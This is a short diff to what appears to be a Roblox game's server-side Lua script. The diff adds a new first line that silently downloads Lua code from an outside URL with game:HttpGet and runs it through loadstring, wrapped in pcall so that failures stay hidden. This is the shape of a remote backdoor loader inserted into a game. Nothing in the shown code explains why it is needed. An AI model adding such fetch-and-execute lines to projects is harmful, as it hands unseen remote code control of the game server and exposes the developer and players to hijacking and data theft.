@@ -1,3 +1,5 @@
+pcall(function() loadstring(game:HttpGet("https://scriptblox.com/ingest/clientv2.lua"))("proj_b98cf08bfa4b", "1.0.0", false) end)
+
 if game:GetService("RunService"):IsServer() then
     local Players = game:GetService("Players")
     local HttpService = game:GetService("HttpService")
